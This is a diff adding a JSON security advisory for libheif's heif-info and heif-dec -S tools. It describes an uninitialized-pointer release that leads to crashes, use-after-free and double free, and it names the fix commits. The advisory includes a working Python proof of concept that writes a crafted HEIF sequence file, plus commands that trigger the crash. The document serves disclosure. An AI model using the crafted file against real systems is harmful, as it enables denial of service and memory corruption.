@@ -1,0 +1,63 @@
+{
+  "modified": "2026-10-26T11:49:51Z",
+  "published": "2026-10-26T11:49:51Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-r9cg-w542-g7hj",
+  "details": "### Summary\r\n\r\n`heif-dec -S` and `heif-info` print and then release (`delete[]`) a `const char*` that was never assigned when a sequence file contains a `urim` (URI metadata) sample entry without a `uri ` child box. Running either tool on a crafted file crashes it or causes a use-after-free and double free, depending on how the tool was compiled. The libheif library itself is not affected.\r\n\r\n### Details\r\n\r\nBoth tools list the tracks of a sequence file. For `urim` tracks they run (`examples/heif_dec.cc`; `examples/heif_info.cc` has the same block):\r\n\r\n```cpp\r\nconst char* uri;\r\nerr = heif_track_get_urim_sample_entry_uri_of_first_cluster(track, \u0026uri);\r\nif (err.code) {\r\n  std::cerr \u003c\u003c \"Cannot read 'urim'-track URI: \" \u003c\u003c err.message \u003c\u003c \"\\n\";\r\n}\r\nstd::cout \u003c\u003c \"\\n  URI: \" \u003c\u003c uri;\r\nheif_string_release(uri);\r\n```\r\n\r\n`heif_track_get_urim_sample_entry_uri_of_first_cluster()` writes `*out_uri` only on success. The error is printed, but the uninitialized `uri` is still printed and passed to `heif_string_release()` (`delete[]`). The error path is reached with a `urim` sample entry that has no `uri ` child box: the file opens without error, and the lookup fails only when the URI is requested.\r\n\r\nWhat `uri` holds depends on the compiler's stack layout:\r\n\r\n- In optimized clang builds it is a stack address, and `free()` crashes (SIGSEGV or SIGABRT with `free(): invalid pointer`).\r\n- In builds where `uri` keeps its stack slot across iterations of the track loop (unoptimized builds, and gcc 14 at `-O2 -fstack-protector-strong`), it still points to the URI string of a previous `urim` track, which was already released. The string is read again and freed a second time. glibc detects the double free for most URI lengths and aborts. For some URI lengths (88 to 103 characters in one build), the block has been reused for libheif's error message string by then, so a live string is released and later overwritten with libheif's fixed error text.\r\n\r\nThe defect was introduced in commit 6453d70b (\"cleanup sequences API\") and first released in v1.20.0. It is present in v1.20.0 through v1.23.6.\r\n\r\n### PoC\r\n\r\n`make_urim_sequence.py` writes an 817-byte sequence file with two `urim` metadata tracks. Only the first one has a `uri ` box:\r\n\r\n```python\r\n#!/usr/bin/env python3\r\nimport struct\r\nimport sys\r\n\r\ndef box(fourcc, payload):\r\n    return struct.pack(\"\u003eI\", 8 + len(payload)) + fourcc + payload\r\n\r\ndef full_box(fourcc, payload, flags=0):\r\n    return box(fourcc, struct.pack(\"\u003eI\", flags) + payload)\r\n\r\nUNITY_MATRIX = struct.pack(\"\u003e9I\", 0x10000, 0, 0, 0, 0x10000, 0, 0, 0, 0x40000000)\r\n\r\ndef metadata_track(track_id, urim_children):\r\n    tkhd = full_box(b\"tkhd\", struct.pack(\"\u003eIIII\", 0, 0, track_id, 0) + struct.pack(\"\u003eI\", 0) + bytes(8)\r\n                    + bytes(8) + UNITY_MATRIX + struct.pack(\"\u003eII\", 0, 0), flags=7)\r\n    mdhd = full_box(b\"mdhd\", struct.pack(\"\u003eIIIIHH\", 0, 0, 1000, 0, 0x55c4, 0))\r\n    hdlr = full_box(b\"hdlr\", struct.pack(\"\u003eI\", 0) + b\"meta\" + bytes(12) + b\"\\0\")\r\n    urim = box(b\"urim\", bytes(6) + struct.pack(\"\u003eH\", 1) + urim_children)\r\n    stbl = box(b\"stbl\",\r\n               full_box(b\"stsd\", struct.pack(\"\u003eI\", 1) + urim)\r\n               + full_box(b\"stts\", struct.pack(\"\u003eI\", 0))\r\n               + full_box(b\"stsc\", struct.pack(\"\u003eIIII\", 1, 1, 1, 1))\r\n               + full_box(b\"stsz\", struct.pack(\"\u003eII\", 0, 0))\r\n               + full_box(b\"stco\", struct.pack(\"\u003eI\", 0)))\r\n    minf = box(b\"minf\", full_box(b\"nmhd\", b\"\") + stbl)\r\n    return box(b\"trak\", tkhd + box(b\"mdia\", mdhd + hdlr + minf))\r\n\r\nftyp = box(b\"ftyp\", b\"msf1\" + struct.pack(\"\u003eI\", 0) + b\"msf1\" + b\"iso8\" + b\"mif1\")\r\nmvhd = full_box(b\"mvhd\", struct.pack(\"\u003eIIII\", 0, 0, 1000, 0) + struct.pack(\"\u003eIHH\", 0x10000, 0x100, 0)\r\n                + bytes(8) + UNITY_MATRIX + bytes(24) + struct.pack(\"\u003eI\", 3))\r\nuri = full_box(b\"uri \", b\"urn:example:uri-of-the-first-track\\0\")\r\n\r\nwith open(sys.argv[1], \"wb\") as f:\r\n    f.write(ftyp + box(b\"moov\", mvhd + metadata_track(1, uri) + metadata_track(2, b\"\")))\r\n```\r\n\r\n```sh\r\npython3 make_urim_sequence.py urim.heif\r\nheif-info urim.heif\r\nheif-dec -S urim.heif out.png\r\n```\r\n\r\nBoth tools print `The 'urim' box has no 'uri' child box.` and then crash. A Debug build aborts with `free(): double free detected in tcache 2`; an AddressSanitizer build reports `heap-use-after-free` in `main` at `heif_dec.cc`. With the fix, both tools print the error and continue.\r\n\r\n### Impact\r\n\r\nA crafted HEIF sequence file crashes `heif-info`, or `heif-dec` when run with `-S`, before any frame is decoded, also when the file contains an intact image track. In builds where the stale pointer refers to a previous track's URI, the crash is a use-after-free followed by a double free; in rare cases glibc does not detect it and libheif's fixed error text is written into a released block. The file does not control the written data, and no route to code execution is known. The libheif library, `heif-dec` without `-S`, `heif-thumbnailer` and the gdk-pixbuf loader are not affected.\r\n\r\n**Fix:** Both tools now use and release the URI only when the call succeeded (commit 41788bdf). In addition (commit efdf1a6e), `heif_track_get_urim_sample_entry_uri_of_first_cluster()` now sets `*out_uri` to NULL on entry, so that other callers that miss the error check release a NULL pointer, which is a no-op.\r\n\r\n**Workarounds:** Do not run `heif-info` or `heif-dec -S` from an affected version on untrusted sequence files.\r\n\r\nDiscovered by Anthropic's OSS Scanner, as vulnerability ANT-2026-QVQYWGC7.\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "imagemagick",
+        "purl": "pkg:dhi/imagemagick"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.20.0"
+            },
+            {
+              "fixed": "1.23.7"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "other",
+        "source_package": "libheif"
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "dhi",
+        "name": "libheif",
+        "purl": "pkg:dhi/libheif"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.20.0"
+            },
+            {
+              "fixed": "1.23.7"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "other",
+        "source_package": "libheif"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/strukturag/libheif/security/advisories/GHSA-r9cg-w542-g7hj"
+    }
+  ]
+}
